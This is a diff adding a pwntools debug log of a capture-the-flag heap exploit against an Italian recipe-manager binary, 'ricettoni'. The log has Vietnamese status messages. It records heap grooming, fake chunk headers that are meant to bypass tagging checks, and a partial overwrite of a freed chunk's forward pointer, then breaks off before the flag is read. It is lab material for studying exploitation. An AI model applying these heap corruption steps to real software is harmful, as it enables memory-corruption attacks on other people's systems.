@@ -1,0 +1,325 @@
+[x] Starting local process './ld-linux-x86-64.so.2' argv=[b'./ld-linux-x86-64.so.2', b'./ricettoni']  env={b'LD_PRELOAD': b'./libc.so.6'} 
+[+] Starting local process './ld-linux-x86-64.so.2' argv=[b'./ld-linux-x86-64.so.2', b'./ricettoni']  env={b'LD_PRELOAD': b'./libc.so.6'} : pid 24699
+[*] Bắt đầu setup Heap Layout...
+[DEBUG] Received 0x9e bytes:
+    b'Ricetta segreta caricata!\n'
+    b'Benvenuti nel ricettario!\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x5 bytes:
+    b'1056\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x420 bytes:
+    b'A' * 0x420
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x5 bytes:
+    b'1280\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x500 bytes:
+    b'B' * 0x500
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'40\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x28 bytes:
+    b'G' * 0x28
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'40\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x28 bytes:
+    b'T' * 0x28
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x3 bytes:
+    b'24\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x18 bytes:
+    b'P' * 0x18
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x2f bytes:
+    b"Inserisci l'indice della ricetta da eliminare: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x8a bytes:
+    b'Ricetta eliminata con successo.\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x2f bytes:
+    b"Inserisci l'indice della ricetta da eliminare: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x8a bytes:
+    b'Ricetta eliminata con successo.\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x2f bytes:
+    b"Inserisci l'indice della ricetta da eliminare: "
+[DEBUG] Sent 0x2 bytes:
+    b'0\n'
+[*] Tạo Overwriter1 để bypass MTE và Fake Next Chunk...
+[DEBUG] Received 0x8a bytes:
+    b'Ricetta eliminata con successo.\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x5 bytes:
+    b'1144\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x478 bytes:
+    00000000  58 58 58 58  58 58 58 58  58 58 58 58  58 58 58 58  │XXXX│XXXX│XXXX│XXXX│
+    *
+    00000410  58 58 58 58  58 58 58 58  00 00 00 00  00 00 00 00  │XXXX│XXXX│····│····│
+    00000420  51 00 00 00  00 00 00 00  00 00 00 00  00 00 00 00  │Q···│····│····│····│
+    00000430  00 00 00 00  00 00 00 00  00 00 00 00  00 00 00 00  │····│····│····│····│
+    *
+    00000470  21 00 00 00  00 00 00 00                            │!···│····│
+    00000478
+[DEBUG] Received 0x1e bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+[DEBUG] Received 0x4c bytes:
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x2f bytes:
+    b"Inserisci l'indice della ricetta da eliminare: "
+[DEBUG] Sent 0x2 bytes:
+    b'9\n'
+[DEBUG] Received 0x8a bytes:
+    b'Ricetta eliminata con successo.\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'3\n'
+[DEBUG] Received 0x2f bytes:
+    b"Inserisci l'indice della ricetta da eliminare: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[*] Thực hiện Partial Overwrite trên fd của B...
+[DEBUG] Received 0x8a bytes:
+    b'Ricetta eliminata con successo.\n'
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
+[DEBUG] Received 0x26 bytes:
+    b'Inserisci la lunghezza della ricetta: '
+[DEBUG] Sent 0x5 bytes:
+    b'1066\n'
+[DEBUG] Received 0x16 bytes:
+    b'Inserisci la ricetta: '
+[DEBUG] Sent 0x42a bytes:
+    00000000  58 58 58 58  58 58 58 58  58 58 58 58  58 58 58 58  │XXXX│XXXX│XXXX│XXXX│
+    *
+    00000410  58 58 58 58  58 58 58 58  00 00 00 00  00 00 00 00  │XXXX│XXXX│····│····│
+    00000420  51 00 00 00  00 00 00 00  60 03                     │Q···│····│`·│
+    0000042a
+[*] running in new terminal: ['/usr/bin/gdb', '-q', './ld-linux-x86-64.so.2', '-p', '24699']
+[DEBUG] Created script for new terminal:
+    #!/home/zenniskayy/venv/bin/python
+    import os
+    os.execve('/usr/bin/gdb', ['/usr/bin/gdb', '-q', './ld-linux-x86-64.so.2', '-p', '24699'], os.environ)
+[DEBUG] Launching a new terminal: ['/mnt/c/Windows/system32/cmd.exe', '/c', 'start', 'cmd.exe', '/c', 'wsl.exe', '/tmp/tmpkn2mvykk']
+[x] Waiting for debugger
+[+] Waiting for debugger: Done
+[*] Lấy chunk Flag và đọc cờ...
+[DEBUG] Received 0x6a bytes:
+    b'1. Aggiungi una nuova ricetta\n'
+    b'2. Visualizza una ricetta\n'
+    b'3. Elimina una ricetta\n'
+    b'4. Esci\n'
+    b"Scegli un'opzione: "
+[DEBUG] Sent 0x2 bytes:
+    b'1\n'
